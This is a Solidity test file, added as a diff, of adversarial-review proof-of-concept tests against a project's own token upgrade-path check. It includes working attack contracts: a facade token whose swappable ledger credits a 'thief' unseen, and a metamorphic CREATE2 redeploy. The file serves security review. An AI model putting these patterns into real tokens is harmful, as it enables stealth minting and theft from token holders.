@@ -1,0 +1,192 @@
+// SPDX-License-Identifier: MIT
+pragma solidity 0.8.26;
+
+// REVIEWER 2 PoCs (adversarial review of ef0841c..HEAD). Spike/test code only. A test_R2_* that PASSES demonstrates
+// the behaviour named in its title; test_R2_HOLDS_* PASSES when the fix held against the attempt.
+
+import {Test, console} from "forge-std/Test.sol";
+import {FieldIds} from "bw/lib/FieldIds.sol";
+import {FingerprintEncoding} from "bw/lib/FingerprintEncoding.sol";
+import {IBreakwaterHook} from "bw/interfaces/IBreakwaterHook.sol";
+import {G5MockTokenV1, G5Reader} from "./G5Fixtures.sol";
+
+/// Facade token (S-12 shape): no DELEGATECALL/CALLCODE anywhere; balances live in an owner-settable ledger it CALLs.
+contract R2Ledger {
+    mapping(address => uint256) public bal;
+    address public immutable token;
+
+    constructor(address t) {
+        token = t;
+    }
+
+    function set(address a, uint256 v) external {
+        require(msg.sender == token, "only token");
+        bal[a] = v;
+    }
+}
+
+contract R2FacadeToken {
+    address public owner;
+    address public ledger; // owner-settable: the "upgrade"
+    uint256 public totalSupply;
+
+    constructor() {
+        owner = msg.sender;
+    }
+
+    function setLedger(address l) external {
+        require(msg.sender == owner, "owner");
+        ledger = l;
+    }
+
+    function balanceOf(address a) external view returns (uint256) {
+        return R2Ledger(ledger).bal(a);
+    }
+
+    function mint(address to, uint256 v) external {
+        require(msg.sender == owner, "owner");
+        totalSupply += v;
+        R2Ledger(ledger).set(to, R2Ledger(ledger).bal(to) + v);
+    }
+
+    /// Writes through to the ledger; the new ledger can be pre-seeded by the token itself (owner-only setter path).
+    function adminSet(address a, uint256 v) external {
+        require(msg.sender == owner, "owner");
+        R2Ledger(ledger).set(a, v);
+    }
+}
+
+/// A token whose code contains SELFDESTRUCT (0xff) on an instruction boundary.
+contract R2SelfDestructible {
+    uint256 public totalSupply = 1;
+
+    function kill() external {
+        selfdestruct(payable(msg.sender));
+    }
+}
+
+/// Metamorphic factory: fixed init code (R2Meta's creation code), so the CREATE2 address AND the runtime are the same
+/// every time; the constructor pulls the storage it writes from the factory.
+contract R2Meta {
+    uint256 public totalSupply;
+    mapping(address => uint256) public balanceOf;
+
+    constructor() {
+        (uint256 s, address who, uint256 credit) = R2MetaFactory(msg.sender).cfg();
+        totalSupply = s;
+        balanceOf[who] = credit;
+    }
+
+    function kill() external {
+        selfdestruct(payable(msg.sender));
+    }
+}
+
+contract R2MetaFactory {
+    uint256 public s;
+    address public who;
+    uint256 public credit;
+
+    function cfg() external view returns (uint256, address, uint256) {
+        return (s, who, credit);
+    }
+
+    function deploy(uint256 s_, address who_, uint256 credit_) external returns (address a) {
+        s = s_;
+        who = who_;
+        credit = credit_;
+        a = address(new R2Meta{salt: bytes32(0)}());
+    }
+}
+
+contract G5Reviewer2 is Test {
+    G5Reader internal reader = new G5Reader();
+
+    function _p(bytes32 h) internal pure returns (bytes32[3] memory p) {
+        p[0] = h;
+    }
+
+    /// R2-1: assertReadable (the U0 deploy check) accepts addresses with NO code: a never-touched address (pin 0),
+    ///       a funded EOA (pin keccak("")), and a precompile. `scan` over 0 bytes finds nothing.
+    function test_R2_1_codelessAndPrecompileAcceptedAsU0() public {
+        address never = makeAddr("neverTouched");
+        assertEq(never.codehash, bytes32(0));
+        reader.assertReadable(FieldIds.U0, never, address(0), _p(bytes32(0)));
+
+        address eoa = makeAddr("fundedEoa");
+        vm.deal(eoa, 1 ether);
+        assertEq(eoa.codehash, keccak256(""));
+        reader.assertReadable(FieldIds.U0, eoa, address(0), _p(keccak256("")));
+
+        address pre = address(2); // SHA-256 precompile
+        reader.assertReadable(FieldIds.U0, pre, address(0), _p(pre.codehash));
+        console.log("R2-1: never-touched, funded EOA and precompile 0x02 all accepted as U0");
+    }
+
+    /// R2-2 (the S-12 facade route, DOCUMENTED as not claimed): a token without DELEGATECALL that CALLs an
+    ///       owner-settable ledger is accepted as U0; swapping the ledger credits 1e30 with totalSupply and the U0 fh4
+    ///       unchanged. This is an "upgrade path" on an ACCEPTED token.
+    function test_R2_2_facadeAcceptedAsU0_thenLedgerSwapStealthCredit() public {
+        R2FacadeToken t = new R2FacadeToken();
+        t.setLedger(address(new R2Ledger(address(t))));
+        t.mint(address(0xBEEF), 1000e18);
+        assertFalse(reader.refusesU0(address(t)), "walk accepts the facade");
+        bytes32[3] memory p = _p(address(t).codehash);
+        reader.assertReadable(FieldIds.U0, address(t), address(0), p);
+        bytes32 fh4 = reader.read(FieldIds.U0, address(t), address(0), p);
+        uint256 supply = t.totalSupply();
+
+        address thief = makeAddr("thief");
+        t.setLedger(address(new R2Ledger(address(t)))); // the "upgrade"
+        t.adminSet(thief, 1e30);
+        t.adminSet(address(0xBEEF), 1000e18);
+
+        assertEq(t.balanceOf(thief), 1e30);
+        assertEq(t.totalSupply(), supply, "totalSupply unchanged: F7 blind");
+        assertEq(reader.read(FieldIds.U0, address(t), address(0), p), fh4, "U0 fh4 unchanged: F4 blind");
+        assertEq(fh4, FingerprintEncoding.hashF4U0(address(t).codehash));
+    }
+
+    /// R2-3 (cheap half): the U0 walk does not refuse SELFDESTRUCT. Under EIP-6780 (cancun) only a same-tx
+    ///       create+destroy deletes code, so this only matters inside the creation transaction (see R2-3b).
+    function test_R2_3_walkAcceptsSelfdestructCode() public {
+        R2SelfDestructible t = new R2SelfDestructible();
+        assertFalse(reader.refusesU0(address(t)));
+        reader.assertReadable(FieldIds.U0, address(t), address(0), _p(address(t).codehash));
+    }
+
+    /// R2-3b: metamorphic redeploy. Needs `forge test --isolate` (each top-level call its own tx). Without isolate
+    ///        the code is still present after kill() and the test skips itself (so a plain `forge test` stays green).
+    R2MetaFactory internal f;
+    address internal meta;
+    bytes32 internal pinnedCh;
+
+    function test_R2_3b_metamorphicSameRuntimeDifferentStorage_isolateOnly() public {
+        f = new R2MetaFactory();
+        meta = f.deploy(1000e18, address(0), 0);
+        pinnedCh = meta.codehash;
+        reader.assertReadable(FieldIds.U0, meta, address(0), _p(pinnedCh));
+        R2Meta(meta).kill(); // a SEPARATE call; with --isolate it is a separate tx -> EIP-6780: NOT deleted
+        if (meta.code.length != 0) {
+            console.log("R2-3b: code survives a selfdestruct outside the creation tx (EIP-6780 holds); skipping");
+            vm.skip(true);
+        }
+        address again = f.deploy(1000e18, makeAddr("thief"), 1e30);
+        assertEq(again, meta);
+        assertEq(again.codehash, pinnedCh);
+    }
+
+    /// HOLDS: class ids 1..4 and > 4 are refused for a plain token; pinned[1]/[2] are ignored for U0.
+    function test_R2_HOLDS_nonU0ClassesRefused_pinsIgnoredForU0() public {
+        G5MockTokenV1 plain = new G5MockTokenV1();
+        bytes32[3] memory p = _p(address(plain).codehash);
+        uint8[6] memory cls = [uint8(1), 2, 3, 4, 5, 255];
+        for (uint256 i; i < cls.length; ++i) {
+            vm.expectRevert(IBreakwaterHook.UnreadableUpgradePath.selector);
+            reader.assertReadable(cls[i], address(plain), address(0), p);
+        }
+        p[1] = bytes32(uint256(0xdead));
+        p[2] = bytes32(uint256(0xbeef));
+        reader.assertReadable(FieldIds.U0, address(plain), address(0xdead), p);
+    }
+}
